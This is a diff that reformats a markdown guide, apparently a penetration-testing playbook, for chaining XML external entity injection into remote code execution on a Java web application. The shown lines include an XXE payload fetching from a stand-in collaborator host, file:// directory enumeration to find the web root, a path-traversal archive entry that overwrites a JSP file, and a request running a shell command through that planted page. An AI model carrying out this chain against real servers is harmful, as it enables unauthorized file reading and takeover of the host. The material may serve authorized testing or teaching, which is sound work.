@@ -33,7 +33,7 @@ Test local file entities before remote (HTTP/FTP). Outbound network connections 
 </packageinfo>
 ```
 
-2. Test local file read:
+1. Test local file read:
 
 ```xml
 <?xml version="1.0"?>
@@ -45,6 +45,7 @@ Test local file entities before remote (HTTP/FTP). Outbound network connections 
 ```
 
 1. Test remote entity (expect to fail if egress filtered — not conclusive):
+
 ```xml
 <?xml version="1.0"?>
 <!DOCTYPE title [<!ENTITY xxe SYSTEM 'https://collaborator.example.com/xxe'>]>
@@ -66,6 +67,7 @@ Java's `file://` scheme with trailing slash returns directory listing:
 ```
 
 Iterate: `file:///`, `file:///home/`, `file:///home/web/` until web root found. Map discovered JSP files to public URLs:
+
 - `/home/web/resources/templates/sitemap.jsp` → `https://target.example.com/sitemap`
 
 **Phase 3 — Craft traversal archive**
@@ -109,6 +111,7 @@ Entry name produced: `../../../../../../home/web/resources/templates/sitemap.jsp
 ### Example Requests and Responses
 
 **XXE local file read:**
+
 ```http
 HTTP/1.1 200 OK
 Content-Type: application/json
@@ -120,6 +123,7 @@ Content-Type: application/json
 ```
 
 **Directory listing:**
+
 ```http
 {
   "title": "sitemap.jsp\nindex.jsp\nerror.jsp\n..."
@@ -127,6 +131,7 @@ Content-Type: application/json
 ```
 
 **Shell execution:**
+
 ```http
 GET /sitemap?secret_param=id HTTP/1.1
 
